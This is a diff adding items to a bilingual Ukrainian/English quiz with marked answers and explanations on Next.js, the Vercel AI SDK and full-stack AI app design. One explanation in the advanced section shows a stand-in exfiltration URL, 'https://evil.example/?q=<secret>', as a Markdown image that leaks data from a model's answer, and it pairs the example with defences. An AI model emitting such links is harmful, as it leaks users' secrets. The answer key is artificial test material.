+en: A Server Component declares an inline Server Action that uses an `apiKey` variable read in the component body. Why is this risky?
+
+- [ ] uk: Ризику немає: inline-дії ніколи не передають на клієнт жодних даних із замикання
+  en: There is no risk: inline actions never send any closure data to the client at all
+- [ ] uk: `apiKey` стане частиною URL дії й осяде в логах проксі та CDN у відкритому вигляді
+  en: `apiKey` becomes part of the action URL and lands in proxy and CDN logs in plain text
+- [ ] uk: Компонент стане клієнтським, і весь його код разом з ключем потрапить у bundle
+  en: The component becomes a client component, and all its code, key included, goes into the bundle
+- [x] uk: Захоплені змінні їдуть на клієнт і назад (зашифровані); ключ читайте в самій дії
+  en: Captured variables travel to the client and back (encrypted); read the key inside the action
+
+why.uk: Next.js шифрує змінні замикання, але документація радить не покладатися лише на це. Секрет, прочитаний усередині дії чи в `server-only` модулі, взагалі не залишає сервер.
+why.en: Next.js encrypts closed-over variables, but the docs advise against relying on that alone. A secret read inside the action or in a `server-only` module never leaves the server at all.
+
+#### 8
+
+uk: Команда хоче поставити `export const runtime = 'edge'` на Route Handler чату, щоб «було швидше». Handler пише історію через драйвер `pg` і використовує Node SDK провайдера. Що відповісти?
+en: The team wants to set `export const runtime = 'edge'` on the chat Route Handler "to make it faster". The handler writes history through the `pg` driver and uses the provider's Node SDK. What do you answer?
+
+- [ ] uk: Edge обовʼязковий для стрімінгу, тож інакше відповідь прийде одним шматком
+  en: Edge is required for streaming, otherwise the response arrives in one piece
+- [x] uk: Лишити Node.js runtime: в edge немає повних Node API, а стрімінг працює й так
+  en: Keep the Node.js runtime: edge lacks full Node APIs, and streaming works anyway
+- [ ] uk: Перейти на edge і замінити `pg` на `fs`, бо файлова система там доступна
+  en: Switch to edge and replace `pg` with `fs`, since the file system is available there
+- [ ] uk: Edge знімає ліміт часу виконання, тож довгі відповіді моделі ніколи не обріжуться
+  en: Edge removes the execution time limit, so long model responses are never cut off
+
+why.uk: Node.js — runtime за замовчуванням, і в ньому працюють драйвери баз та Node SDK. Затримку відповіді моделі визначає сам провайдер, тож edge тут мало що дає, а сумісність ламає.
+why.en: Node.js is the default runtime, and database drivers and Node SDKs work in it. The model's latency is set by the provider, so edge gains little here and breaks compatibility.
+
+#### 9
+
+uk: Server Component читає рядок `user` з бази й передає його цілим у Client Component `<Profile user={user} />`, який показує лише імʼя. Що тут не так?
+en: A Server Component reads a `user` row from the database and passes it whole to a Client Component `<Profile user={user} />` that shows only the name. What is wrong here?
+
+- [ ] uk: Нічого: Next.js сам відфільтрує й передасть Client Component лише ті поля, які він рендерить
+  en: Nothing: Next.js filters the props and sends the Client Component only the fields it renders
+- [ ] uk: Великий prop сповільнить гідрацію сторінки, але безпеці застосунку це ніяк не шкодить
+  en: A large prop slows down page hydration, but it does no harm to the app's security at all
+- [ ] uk: Рядок з бази не серіалізується, тож сторінка впаде з помилкою ще під час рендеру
+  en: A database row is not serializable, so the page fails with an error during rendering
+- [x] uk: Усі поля, навіть приватні, йдуть у RSC payload; передавайте DTO лише з потрібним
+  en: Every field, private ones too, goes into the RSC payload; pass a DTO with just what is needed
+
+why.uk: Props Client Component повністю потрапляють у відповідь, яку бачить браузер. Data Access Layer має повертати мінімальні DTO, а не сирі записи з бази.
+why.en: A Client Component's props go into the response the browser sees, in full. A Data Access Layer should return minimal DTOs, not raw database rows.
+
+#### 10
+
+uk: Після відповіді моделі Route Handler пише usage у сервіс аналітики, і це додає до відповіді 300 мс. Записи не критичні. Що зробити в Next.js?
+en: After the model responds, a Route Handler writes usage to an analytics service, and that adds 300 ms to the response. The records are not critical. What do you do in Next.js?
+
+- [x] uk: Обгорнути запис в `after()`, щоб він виконався після відповіді
+  en: Wrap the write in `after()` so it runs after the response is sent
+- [ ] uk: Викликати запис без `await`, бо serverless гарантує завершення promise
+  en: Call the write without `await`, since serverless guarantees the promise finishes
+- [ ] uk: Перенести запис у `useEffect` на клієнті після отримання відповіді
+  en: Move the write into a `useEffect` on the client once the response arrives
+- [ ] uk: Перенести запис у proxy, бо він працює паралельно з handler
+  en: Move the write into the proxy, because it runs in parallel with the handler
+
+why.uk: `after()` планує роботу після відповіді й на serverless продовжує життя функції через `waitUntil`. Promise без `await` там може обірватися разом з функцією. Для критичних записів `after()` не підходить, бо він best-effort.
+why.en: `after()` schedules work after the response and on serverless keeps the function alive through `waitUntil`. A promise without `await` may be cut off along with the function there. For critical writes `after()` is not enough, as it is best-effort.
 
 ## Skill: ai-sdk-ui
 
@@ -627,6 +1119,155 @@ en: What is the main reason to use the AI SDK instead of a provider SDK directly
 why.uk: AI SDK не впливає на якість моделі, але знімає рутину: однаковий код для різних провайдерів, tools і structured output, а також протокол і hooks для streaming UI. Прямий SDK має сенс, коли потрібна функція провайдера, якої немає в AI SDK.
 why.en: The AI SDK does not affect model quality, but it removes routine work: the same code for different providers, tools and structured output, plus a protocol and hooks for a streaming UI. A direct SDK makes sense when you need a provider feature the AI SDK lacks.
 
+#### 7
+
+uk: Tool `showWeather` має `execute` на сервері. У `message.parts` прийшов part `tool-showWeather` зі станом `input-streaming`. Що UI може показати в цей момент?
+en: A `showWeather` tool has an `execute` on the server. A `tool-showWeather` part arrives in `message.parts` with the state `input-streaming`. What can the UI show at this moment?
+
+- [ ] uk: Готовий результат tool, бо цей стан означає, що `execute` уже стрімить свій вихід клієнту
+  en: The finished tool result, since this state means `execute` is already streaming its output to the client
+- [x] uk: Skeleton або неповні аргументи з `part.input`, бо модель ще генерує вхід
+  en: A skeleton or the incomplete arguments from `part.input`, as the model is still generating the input
+- [ ] uk: Повідомлення про помилку, бо tool ще не отримав від моделі валідних аргументів
+  en: An error message, because the tool has not yet received valid arguments from the model
+- [ ] uk: Кнопки підтвердження, бо в цьому стані tool чекає на дозвіл користувача
+  en: Confirmation buttons, because in this state the tool waits for the user's permission
+
+why.uk: У стані `input-streaming` модель ще дописує аргументи, тож `part.input` неповний і не валідований. Після `input-available` викликається `execute`, а результат зʼявляється в стані `output-available`.
+why.en: In the `input-streaming` state the model is still writing the arguments, so `part.input` is incomplete and not validated. After `input-available` the `execute` runs, and the result appears in the `output-available` state.
+
+#### 8
+
+uk: Tool `getLocation` не має `execute` на сервері: його виконує браузер. Як модель отримає результат?
+en: A `getLocation` tool has no `execute` on the server: the browser runs it. How does the model get the result?
+
+- [ ] uk: Route Handler тримає потік відкритим і чекає, поки браузер надішле результат у той самий запит
+  en: The Route Handler keeps the stream open and waits for the browser to send the result into the same request
+- [ ] uk: Браузер сам викликає провайдера з результатом, минаючи Route Handler, щоб заощадити запит
+  en: The browser calls the provider itself with the result, bypassing the Route Handler to save a request
+- [ ] uk: Модель передбачає результат сама, бо tool без `execute` описує лише формат відповіді
+  en: The model predicts the result itself, since a tool without `execute` only describes the answer format
+- [x] uk: Клієнт додає його через `addToolOutput`, і чат робить новий запит (`sendAutomaticallyWhen`)
+  en: The client adds it with `addToolOutput`, and the chat sends a new request (`sendAutomaticallyWhen`)
+
+why.uk: Серверний крок завершується на виклику tool без `execute`. Клієнт виконує tool в `onToolCall`, передає результат через `addToolOutput`, а `sendAutomaticallyWhen: lastAssistantMessageIsCompleteWithToolCalls` надсилає історію назад, і модель продовжує.
+why.en: The server step ends at the call of a tool without `execute`. The client runs the tool in `onToolCall`, passes the result with `addToolOutput`, and `sendAutomaticallyWhen: lastAssistantMessageIsCompleteWithToolCalls` sends the history back so the model continues.
+
+#### 9
+
+uk: Модель має повернути 10 карток рецептів, і UI хоче показувати кожну картку, щойно вона повністю готова й перевірена схемою. Що використати в `streamText`?
+en: The model must return 10 recipe cards, and the UI wants to show each card as soon as it is complete and checked against the schema. What do you use in `streamText`?
+
+- [ ] uk: `Output.object` зі схемою масиву й рендер кожного обʼєкта з `partialOutputStream`
+  en: `Output.object` with an array schema, rendering every object from `partialOutputStream`
+- [x] uk: `Output.array({ element })` і `elementStream`, що дає лише готові валідні елементи
+  en: `Output.array({ element })` with `elementStream` of complete, validated elements
+- [ ] uk: `Output.choice` з десятьма варіантами, по одному на кожну картку рецепта
+  en: `Output.choice` with ten options, one for each recipe card
+- [ ] uk: Звичайний `textStream` і `JSON.parse` кожного chunk, бо chunk містить одну картку
+  en: A plain `textStream` with `JSON.parse` on every chunk, since a chunk holds one card
+
+why.uk: `elementStream` віддає кожен елемент масиву, лише коли він завершений і пройшов валідацію схемою елемента. `partialOutputStream` дає неперевірені часткові обʼєкти, тож картка зʼявилася б напівпорожньою.
+why.en: `elementStream` emits each array element only once it is complete and has passed the element schema. `partialOutputStream` yields unvalidated partial objects, so a card would show up half-empty.
+
+#### 10
+
+uk: Користувач надіслав повідомлення, а перший токен ще не прийшов. Який `status` повертає `useChat`, щоб показати індикатор «думає»?
+en: The user sent a message, and the first token has not arrived yet. Which `status` does `useChat` return, so you can show a "thinking" indicator?
+
+- [ ] `ready`
+- [ ] `streaming`
+- [x] `submitted`
+- [ ] `error`
+
+why.uk: `submitted` означає, що запит надіслано, але потік ще не почався; `streaming` вмикається з першими даними, а `ready` — коли відповідь завершена і можна надсилати нове повідомлення.
+why.en: `submitted` means the request was sent but the stream has not started; `streaming` begins with the first data, and `ready` means the answer is complete and a new message can be sent.
+
+#### 11
+
+uk: Під час стриму провайдер повернув помилку з внутрішніми деталями. Що за замовчуванням побачить клієнт `useChat`?
+en: During the stream the provider returned an error with internal details. What does the `useChat` client see by default?
+
+- [ ] uk: Повний текст помилки й stack trace, щоб розробник міг одразу її відлагодити
+  en: The full error text and stack trace, so the developer can debug it right away
+- [x] uk: Загальне замасковане повідомлення; що саме показати, вирішує серверний `onError`
+  en: A generic masked message; a server-side `onError` decides what exactly to show
+- [ ] uk: Нічого: потік просто зависає, доки браузер не закриє зʼєднання за timeout
+  en: Nothing: the stream just hangs until the browser closes the connection on a timeout
+- [ ] uk: HTTP 500 з оригінальним тілом відповіді провайдера замість потоку повідомлень
+  en: An HTTP 500 with the provider's original response body instead of the message stream
+
+why.uk: Помилки в потоці за замовчуванням маскуються («An error occurred.»), щоб не злити ключі, URL чи внутрішні деталі. У серверному `onError` помилку логують і повертають клієнту лише безпечний текст.
+why.en: Stream errors are masked by default ("An error occurred.") so keys, URLs or internal details do not leak. In the server-side `onError` the error is logged and only a safe text goes to the client.
+
+#### 12
+
+uk: Під час RAG-пошуку треба показати статус «Шукаю в 3 документах…», а потім замінити його на «Знайдено 5 фрагментів» у тому самому місці. Як це зробити в AI SDK?
+en: During a RAG search you want to show "Searching 3 documents…" and then replace it with "Found 5 chunks" in the same place. How do you do it in the AI SDK?
+
+- [ ] uk: Дописувати статуси в текст відповіді моделі й вирізати їх на клієнті регулярним виразом
+  en: Append the statuses to the model's answer text and strip them out on the client with a regex
+- [ ] uk: Відкрити окремий SSE-endpoint для статусів і зшивати його з чатом за часом подій
+  en: Open a separate SSE endpoint for statuses and merge it with the chat by event time
+- [ ] uk: Класти статус у metadata повідомлення, бо вона оновлюється з кожним токеном
+  en: Put the status into the message metadata, since metadata updates with every token
+- [x] uk: Писати data part `data-status` з тим самим `id`, і клієнт оновить наявний part
+  en: Write a `data-status` data part with the same `id`, and the client updates the existing part
+
+why.uk: Custom data parts пишуть через `createUIMessageStream` (`writer.write`). Повторний запис з тим самим `id` клієнт зводить в один part, тож статус оновлюється на місці, а не дублюється.
+why.en: Custom data parts are written with `createUIMessageStream` (`writer.write`). A repeated write with the same `id` is reconciled into one part on the client, so the status updates in place instead of duplicating.
+
+#### 13
+
+uk: Під кожною відповіддю треба показати модель і кількість токенів. Як передати ці дані із сервера?
+en: Under every answer you want to show the model and the token count. How do you pass this data from the server?
+
+- [x] uk: Через callback `messageMetadata`, а клієнт читає `message.metadata`
+  en: Through the `messageMetadata` callback, and the client reads `message.metadata`
+- [ ] uk: Дописати їх у кінець тексту відповіді й вирізати на клієнті перед рендером
+  en: Append them to the end of the answer text and cut them out on the client before rendering
+- [ ] uk: Порахувати токени на клієнті за довжиною тексту, бо сервер їх не знає
+  en: Count the tokens on the client by text length, since the server does not know them
+- [ ] uk: Віддати їх у заголовках відповіді Route Handler, бо `useChat` копіює заголовки в повідомлення
+  en: Return them in the Route Handler's response headers, since `useChat` copies headers into the message
+
+why.uk: Metadata описує повідомлення в цілому: її повертає callback `messageMetadata` (наприклад, на part `finish` з usage), і вона доступна як `message.metadata`. Заголовки йдуть ще до генерації, коли usage невідомий, і `useChat` їх у повідомлення не переносить.
+why.en: Metadata describes the message as a whole: the `messageMetadata` callback returns it (for example, on the `finish` part with usage), and it is available as `message.metadata`. Headers go out before generation, when usage is unknown, and `useChat` does not copy them into messages.
+
+#### 14
+
+uk: Route Handler отримує від `useChat` масив `UIMessage`. Навіщо перед `streamText` викликати `convertToModelMessages`?
+en: A Route Handler gets an array of `UIMessage` from `useChat`. Why call `convertToModelMessages` before `streamText`?
+
+- [ ] uk: Щоб стиснути історію й обрізати старі повідомлення під context window моделі
+  en: To compress the history and trim the oldest messages so they fit the model's context window
+- [ ] uk: Щоб зашифрувати повідомлення, перш ніж вони підуть мережею до провайдера
+  en: To encrypt the messages before they are sent on to the provider over the network
+- [x] uk: `UIMessage` містить UI-дані (id, metadata, стани tools), а моделі потрібен інший формат
+  en: A `UIMessage` keeps UI data (ids, metadata, tool states); the model needs another format
+- [ ] uk: Щоб прибрати з історії всі tool calls, бо моделі не можна знову показувати результати tools
+  en: To strip all tool calls from the history, since the model must not see tool results again
+
+why.uk: `UIMessage` — формат для рендеру й збереження: parts зі станами, data parts, metadata. `convertToModelMessages` перетворює його на повідомлення, які розуміє модель, і відкидає суто UI-частини.
+why.en: `UIMessage` is a format for rendering and storage: parts with states, data parts, metadata. `convertToModelMessages` turns it into messages the model understands and drops the UI-only parts.
+
+#### 15
+
+uk: Чому результат tool `showFlights` краще рендерити власним React-компонентом, а не просити модель згенерувати HTML?
+en: Why render the result of a `showFlights` tool with your own React component rather than ask the model to generate HTML?
+
+- [ ] uk: Моделі не вміють генерувати валідну розмітку HTML чи JSX
+  en: Models cannot generate valid HTML or JSX markup
+- [x] uk: Модель дає лише дані за схемою, а вигляд і безпеку контролює ваш код
+  en: The model supplies only data by schema, and your code controls the look and safety
+- [ ] uk: React-компонент дозволяє моделі самій змінювати стилі сторінки під час відповіді
+  en: A React component lets the model change the page styles itself during the answer
+- [ ] uk: HTML від моделі рендериться повільніше, бо браузер парсить його двічі
+  en: HTML from the model renders more slowly, because the browser parses it twice
+
+why.uk: Tool повертає типізовані дані, а компонент рендерить їх однаково й без виконання чужої розмітки. HTML від моделі — це ризик XSS і нестабільний вигляд, навіть коли модель пише його правильно.
+why.en: The tool returns typed data, and the component renders it consistently without running foreign markup. HTML from the model is an XSS risk and an unstable look, even when the model writes it correctly.
+
 ### Quiz: advanced
 
 #### 1
@@ -696,6 +1337,108 @@ en: The model's answer renders as Markdown with arbitrary links and images. What
 
 why.uk: Браузер сам завантажує картинку, тож URL на кшталт `https://evil.example/?q=<секрет>` передає дані без кліку. Захист: санітизація Markdown, дозволені домени для картинок і посилань, рендер tool results лише відомими компонентами з валідованими props.
 why.en: The browser fetches images on its own, so a URL like `https://evil.example/?q=<secret>` sends data without a click. Defences: sanitising Markdown, allowed domains for images and links, and rendering tool results only through known components with validated props.
+
+#### 5
+
+uk: Tool `transferMoney` потребує підтвердження: користувач бачить суму й натискає «Підтвердити». Сервер виконує `execute`, коли бачить схвалення в історії з клієнта. Яка вразливість і як її закрити?
+en: A `transferMoney` tool needs approval: the user sees the amount and presses "Approve". The server runs `execute` when it sees an approval in the history from the client. What is the vulnerability, and how do you close it?
+
+- [ ] uk: Користувач може схвалити той самий переказ двічі; досить вимкнути кнопку одразу після першого кліку
+  en: The user may approve the same transfer twice; disabling the button right after the first click is enough
+- [ ] uk: Модель може обійти крок підтвердження; треба дописати в system prompt, що переказ без схвалення заборонено
+  en: The model can bypass the approval step; add to the system prompt that any transfer without approval is forbidden
+- [x] uk: Схвалення й суму можна підробити; сервер звіряє його зі збереженим викликом (id, вхід) і перевіряє права
+  en: The approval and amount can be forged; the server matches it to the stored call (id, input) and checks rights
+- [ ] uk: Схвалення може загубитися в мережі; зберігати його в `localStorage` і надсилати, доки сервер не відповість
+  en: The approval may get lost on the network; keep it in `localStorage` and resend it until the server answers
+
+why.uk: Схвалення з браузера — це дані користувача. Сервер має зберігати pending-виклик, приймати рішення лише для нього з тим самим входом і ще раз перевіряти права в `execute`; новіші версії AI SDK вміють ревалідувати й підписувати схвалення.
+why.en: An approval from the browser is user data. The server should store the pending call, accept a decision only for it with the same input, and check permissions again in `execute`; newer AI SDK versions can revalidate and sign approvals.
+
+#### 6
+
+uk: Чат увімкнув `resume` у `useChat` і resumable streams через Redis, щоб відповідь переживала перезавантаження сторінки. Тепер «Зупинити» не зупиняє генерацію. Чому і що робити?
+en: A chat enabled `resume` in `useChat` and resumable streams over Redis so an answer survives a page reload. Now "Stop" does not stop generation. Why, and what do you do?
+
+- [x] uk: Із resume закрите зʼєднання — це відключення, а не скасування; потрібен stop-endpoint, що скасовує генерацію
+  en: Resume treats a closed connection as a disconnect, not a cancel; add a stop endpoint that cancels the run
+- [ ] uk: Redis кешує відповідь моделі, тож після `stop()` клієнт бере її з кешу; треба вимкнути TTL для всіх потоків
+  en: Redis caches the model's answer, so after `stop()` the client gets it from the cache; turn off the TTL for streams
+- [ ] uk: `stop()` працює лише до першого токена; після нього сторінку треба перезавантажити, щоб обірвати потік
+  en: `stop()` only works before the first token arrives; after that the page must be reloaded to break the stream
+- [ ] uk: Це помилка конфігурації: передати `abortSignal` у `useChat`, і abort дійде до провайдера, як раніше
+  en: It is a config bug: pass an `abortSignal` to `useChat`, and the abort reaches the provider as before
+
+why.uk: Щоб відповідь пережила перезавантаження, генерація мусить тривати без клієнта, тож abort запиту лише закриває HTTP-зʼєднання. Окремий stop-endpoint зберігає часткову відповідь, скасовує роботу й очищає `activeStreamId`.
+why.en: For an answer to survive a reload, generation must go on without the client, so aborting the request only closes the HTTP connection. A separate stop endpoint saves the partial answer, cancels the work and clears `activeStreamId`.
+
+#### 7
+
+uk: Агент викликає до трьох tools і має завершити відповідь обʼєктом через `output: Output.object(...)`. Ліміт у `stopWhen` — 3 кроки, і інколи структурованого результату немає. Чому?
+en: An agent calls up to three tools and must finish with an object via `output: Output.object(...)`. The `stopWhen` limit is 3 steps, and sometimes there is no structured result. Why?
+
+- [ ] uk: `Output.object` несумісний з tools, тож обʼєкт генерується лише тоді, коли модель не викликала жодного tool
+  en: `Output.object` is incompatible with tools, so the object is generated only when the model called no tool
+- [ ] uk: Zod-схема завелика для провайдера, і він мовчки повертає текст замість обʼєкта
+  en: The Zod schema is too large for the provider, and it silently returns text instead of an object
+- [ ] uk: `stopWhen` рахує кожен tool call окремо, тож три паралельні виклики вичерпують ліміт за один крок
+  en: `stopWhen` counts every tool call separately, so three parallel calls use up the limit in one step
+- [x] uk: Генерація структурованого виходу — теж крок; після трьох кроків з tools на неї не лишається бюджету
+  en: Generating the structured output is a step too; after three tool steps there is no budget left for it
+
+why.uk: Документація AI SDK прямо каже, що structured output рахується як крок, тож ліміт має покривати кроки з tools плюс фінальний. Паралельні tool calls в одній відповіді моделі — це один крок.
+why.en: The AI SDK docs state that structured output counts as a step, so the limit must cover the tool steps plus the final one. Parallel tool calls in one model response are a single step.
+
+#### 8
+
+uk: Сервер пише в потік сотні data parts з прогресом («10%», «20%»…). Збережена історія чатів роздулася, а ці parts тягнуться в наступні запити. Що краще?
+en: The server writes hundreds of progress data parts into the stream ("10%", "20%"…). The stored chat history has bloated, and these parts get dragged into later requests. What is better?
+
+- [ ] uk: Стискати історію gzip перед збереженням у базу й розпаковувати перед кожним запитом
+  en: Compress the history with gzip before saving it and unpack it before every request
+- [x] uk: Позначати прогрес `transient: true` (лише `onData`) або оновлювати один part за `id`
+  en: Mark progress as `transient: true` (only `onData`) or update one part by its `id`
+- [ ] uk: Перенести прогрес у текст відповіді моделі, щоб він зберігався разом із нею
+  en: Move the progress into the model's answer text so it is saved along with it
+- [ ] uk: Видаляти data parts нічним job, який чистить історію всіх чатів у базі
+  en: Delete data parts with a nightly job that cleans the history of every chat
+
+why.uk: Transient parts доходять до клієнта через `onData`, але не потрапляють у `message.parts` та історію. Якщо стан треба зберегти, один part з тим самим `id` оновлюється на місці замість сотні нових.
+why.en: Transient parts reach the client through `onData` but never enter `message.parts` or the history. If the state must be kept, one part with the same `id` is updated in place instead of a hundred new ones.
+
+#### 9
+
+uk: Після перейменування поля у вхідній схемі tool старі чати з бази ламають запити до моделі й рендер. Що зробити?
+en: After a field in a tool's input schema was renamed, old chats from the database break model requests and rendering. What do you do?
+
+- [ ] uk: Видалити всі старі чати, бо після зміни схеми tools історія вже не має жодної цінності
+  en: Delete all old chats, since after a schema change the history has no value anymore
+- [ ] uk: Ніколи не змінювати схеми tools, а нові поля додавати лише в текстовий опис tool для моделі
+  en: Never change tool schemas, and add new fields only to the plain-text tool description for the model
+- [x] uk: Валідувати повідомлення з бази поточними схемами (`validateUIMessages`) і мігрувати старі
+  en: Validate loaded messages against current schemas (`validateUIMessages`) and migrate old ones
+- [ ] uk: Вимкнути TypeScript strict mode, щоб старі повідомлення проходили перевірку типів
+  en: Turn off TypeScript strict mode so that old messages pass the type check
+
+why.uk: Збережені `UIMessage` містять входи й виходи tools у старому форматі. `validateUIMessages` з поточними tools і схемою metadata ловить їх до відправки моделі (`TypeValidationError`), а міграція чи версіонування даних дає старим чатам працювати далі. Типи TypeScript у runtime нічого не перевіряють.
+why.en: Stored `UIMessage`s hold tool inputs and outputs in the old format. `validateUIMessages` with the current tools and metadata schema catches them before they reach the model (`TypeValidationError`), and migrating or versioning the data keeps old chats working. TypeScript types check nothing at runtime.
+
+#### 10
+
+uk: У довгих чатах інтерфейс гальмує під час стриму: на кожен токен перерендерюється весь список повідомлень із Markdown. Що допоможе найбільше?
+en: In long chats the UI lags during streaming: every token re-renders the whole message list with Markdown. What helps most?
+
+- [x] uk: Рідше оновлювати стан `useChat` (опція `throttle`) і мемоізувати готові повідомлення
+  en: Throttle `useChat` updates (the `throttle` option) and memoise finished messages
+- [ ] uk: Вимкнути streaming і показувати відповідь лише цілком, коли генерація вже завершиться
+  en: Turn off streaming and show the answer only in full once it is finished
+- [ ] uk: Перенести рендер Markdown на сервер у Route Handler і стрімити готовий HTML
+  en: Move Markdown rendering to the server in the Route Handler and stream ready HTML
+- [ ] uk: Збільшити `max_tokens`, щоб модель надсилала токени більшими пачками
+  en: Raise `max_tokens` so that the model sends its tokens in larger batches
+
+why.uk: `throttle` обмежує частоту оновлень стану, а мемоізовані компоненти не перерендерюють старі повідомлення, тож змінюється лише останнє. Вимкнення streaming прибирає лаг ціною гіршого UX, а `max_tokens` лише обмежує довжину відповіді.
+why.en: `throttle` limits how often state updates, and memoised components do not re-render old messages, so only the last one changes. Turning off streaming removes the lag at the cost of worse UX, and `max_tokens` only caps the answer length.
 
 ## Skill: fullstack-ai-integration
 
@@ -846,6 +1589,159 @@ en: The frontend on `app.example.com` calls FastAPI on `api.example.com` straigh
 why.uk: CORS-заголовки має віддавати сервер, до якого йде запит, тобто FastAPI. Із credentials браузер відкидає `Access-Control-Allow-Origin: *`, тож потрібен точний origin. `no-cors` дає непрозору відповідь, яку JavaScript не може прочитати. BFF на тому ж origin прибирає CORS зовсім і не робить бекенд публічним.
 why.en: The CORS headers must come from the server the request goes to, that is FastAPI. With credentials the browser rejects `Access-Control-Allow-Origin: *`, so an exact origin is needed. `no-cors` yields an opaque response that JavaScript cannot read. A BFF on the same origin removes CORS altogether and keeps the backend private.
 
+#### 7
+
+uk: Чому AI-endpoint варто обмежувати бюджетом токенів на користувача, а не лише кількістю запитів за хвилину?
+en: Why limit an AI endpoint by a per-user token budget, not only by requests per minute?
+
+- [ ] uk: Бо провайдери рахують ліміти лише в запитах, і токени треба відстежувати самому
+  en: Because providers count their limits only in requests, so you must track tokens yourself
+- [ ] uk: Бо ліміт запитів ламає streaming: кожен токен рахується як окремий запит
+  en: Because a request limit breaks streaming: every token counts as a separate request
+- [ ] uk: Бо ліміт токенів не потребує автентифікації й працює навіть для анонімів
+  en: Because a token limit needs no authentication and works even for anonymous visitors
+- [x] uk: Бо вартість запитів різна: один з довгим контекстом коштує як сотні коротких
+  en: Because request costs vary: one long-context request costs like hundreds of short ones
+
+why.uk: Ліміт лише за кількістю запитів не захищає від кількох дорогих запитів з великими документами чи довгими відповідями. Бюджет токенів або вартості на користувача з сесії обмежує справжні витрати.
+why.en: A limit on request count alone does not protect against a few expensive requests with large documents or long answers. A token or cost budget per user, taken from the session, caps the real spend.
+
+#### 8
+
+uk: Користувач прикріпив до чату PDF на 20 МБ, і клієнт надсилає його в base64 з кожним наступним повідомленням. Що краще?
+en: A user attached a 20 MB PDF to the chat, and the client sends it as base64 with every later message. What is better?
+
+- [x] uk: Завантажити файл у сховище один раз, перевірити тип і розмір, моделі дати URL чи file id
+  en: Upload the file once to storage, check its type and size, and give the model a URL or file id
+- [ ] uk: Стиснути PDF на клієнті до 1 МБ, бо моделі однаково читають лише першу сторінку
+  en: Compress the PDF on the client down to 1 MB, since models read only its first page anyway
+- [ ] uk: Конвертувати PDF у текст у браузері й вставляти його в system prompt кожного запиту
+  en: Convert the PDF to text in the browser and paste it into the system prompt of every single request
+- [ ] uk: Надсилати файл лише в першому повідомленні, бо провайдер памʼятає його між наступними запитами
+  en: Send the file only in the first message, since the provider remembers it between requests
+
+why.uk: Base64 роздуває тіло приблизно на третину, і великий файл їде з кожним запитом. Файл, збережений один раз, передають за URL чи provider file id, а тип і розмір перевіряють на сервері. LLM API stateless, тож провайдер сам файл між запитами не памʼятає.
+why.en: Base64 inflates the body by about a third, and the large file travels with every request. A file stored once is passed by URL or provider file id, with type and size checked on the server. LLM APIs are stateless, so the provider does not remember the file between requests on its own.
+
+#### 9
+
+uk: Бекенд індексує документ кілька хвилин, а UI має показувати прогрес. Клієнт нічого не надсилає у відповідь. Який транспорт найпростіший і достатній?
+en: The backend indexes a document for several minutes, and the UI must show progress. The client sends nothing back. Which transport is the simplest one that is enough?
+
+- [ ] uk: WebSocket, бо лише він дозволяє серверу надсилати дані без запиту клієнта
+  en: WebSocket, since only it lets the server send data without a client request
+- [ ] uk: gRPC прямо з браузера, бо HTTP не підходить для подій тривалістю кілька хвилин
+  en: gRPC straight from the browser, since HTTP does not suit events lasting several minutes
+- [x] uk: SSE або polling статусу задачі, бо дані йдуть лише в один бік
+  en: SSE or polling the job status, since the data flows only one way
+- [ ] uk: Тримати звичайний HTTP-запит відкритим, доки індексація не завершиться
+  en: Keep a plain HTTP request open until the indexing finishes
+
+why.uk: Для односторонніх оновлень SSE працює поверх звичайного HTTP з автоматичним перепідключенням, а polling ще простіший, коли оновлення рідкі. WebSocket потрібен для двостороннього обміну й вимагає більше інфраструктури.
+why.en: For one-way updates SSE runs over plain HTTP with automatic reconnection, and polling is even simpler when updates are rare. WebSocket is for two-way exchange and needs more infrastructure.
+
+#### 10
+
+uk: Чому для чату, що надсилає повідомлення POST-запитом із заголовком `Authorization`, не беруть браузерний `EventSource`?
+en: Why is the browser's `EventSource` not used for a chat that sends messages in a POST request with an `Authorization` header?
+
+- [ ] uk: Він не підтримує UTF-8, тож кирилиця в токенах ламається
+  en: It does not support UTF-8, so non-Latin text in the tokens gets broken
+- [x] uk: Він робить лише GET без власних заголовків; беруть `fetch` і читають потік
+  en: It only sends GET with no custom headers; use `fetch` and read the stream
+- [ ] uk: Він не вміє перепідключатися, тож будь-який обрив мережі губить усю відповідь
+  en: It cannot reconnect, so any short network drop loses the whole answer
+- [ ] uk: Він працює лише з WebSocket-серверами, а не зі звичайними HTTP-відповідями
+  en: It works only with WebSocket servers, not with plain HTTP responses
+
+why.uk: `EventSource` надсилає тільки GET без тіла й без власних заголовків, зате сам перепідключається. Для POST з тілом і токеном читають `response.body` через `fetch`, як і робить `useChat`.
+why.en: `EventSource` sends only GET with no body and no custom headers, though it reconnects on its own. For a POST with a body and a token you read `response.body` via `fetch`, which is what `useChat` does.
+
+#### 11
+
+uk: Прогрес індексації читається через `EventSource`, і після короткого обриву мережі браузер сам перепідключився. Як сервер дізнається, з якої події продовжити?
+en: Indexing progress is read with `EventSource`, and after a brief network drop the browser reconnected on its own. How does the server know which event to continue from?
+
+- [ ] uk: Ніяк: SSE не має механізму відновлення, тож клієнт завжди отримує потік з початку
+  en: It cannot: SSE has no resume mechanism, so the client always gets the stream from the start
+- [ ] uk: Браузер буферизує пропущені події й сам дограє їх після перепідключення
+  en: The browser buffers the missed events and replays them itself after reconnecting
+- [x] uk: Кожна подія має `id:`, а браузер повертає останній у заголовку `Last-Event-ID`
+  en: Each event carries `id:`, and the browser sends the last one back in `Last-Event-ID`
+- [ ] uk: `EventSource` додає до URL параметр `?offset=` з кількістю вже отриманих байтів
+  en: `EventSource` appends an `?offset=` parameter with the number of bytes already received
+
+why.uk: Якщо подія мала поле `id:`, при перепідключенні браузер надсилає його в заголовку `Last-Event-ID`, і сервер дограє пропущене з журналу подій. Без `id:` і збереженої історії події, надіслані під час обриву, губляться.
+why.en: If an event had an `id:` field, on reconnect the browser sends it in the `Last-Event-ID` header, and the server replays what was missed from an event log. Without `id:` and stored history, events sent during the drop are lost.
+
+#### 12
+
+uk: Користувач надсилає повідомлення в чат. Як показати його в UI, щоб інтерфейс відчувався швидким і не губив текст при помилці?
+en: A user sends a chat message. How do you show it in the UI so the interface feels fast and the text is not lost on an error?
+
+- [x] uk: Показати одразу (optimistic UI), а при помилці позначити ненадісланим із повтором
+  en: Show it at once (optimistic UI), and on an error mark it as unsent with a retry button
+- [ ] uk: Показувати лише після того, як сервер збереже його в базу й поверне id
+  en: Show it only after the server saves it to the database and returns an id
+- [ ] uk: Показати одразу, а при помилці мовчки прибрати й очистити поле вводу
